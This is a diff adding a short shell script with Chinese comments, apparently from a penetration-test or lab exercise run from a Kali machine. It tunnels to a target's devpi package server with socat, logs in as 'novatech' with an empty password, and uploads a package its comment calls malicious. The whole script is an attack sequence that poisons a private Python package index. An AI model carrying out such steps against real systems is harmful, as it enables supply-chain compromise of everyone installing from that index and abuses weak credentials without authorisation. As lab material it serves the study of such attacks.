@@ -1,0 +1,14 @@
+# 步驟1：用 socat 把 localhost:3141 轉發到 target（背景執行）
+socat TCP-LISTEN:3141,fork TCP:192.168.71.182:3141 &
+
+# 步驟2：devpi 連線（這次 localhost 會轉發到 target）
+python -m devpi use http://localhost:3141
+
+# 步驟3：用 novatech 帳號登入
+python -m devpi login novatech --password=""
+
+# 步驟4：選擇 index
+python -m devpi use novatech/stable
+
+# 步驟5：上傳惡意套件
+cd /home/kali/novatech-datautils && python -m devpi upload
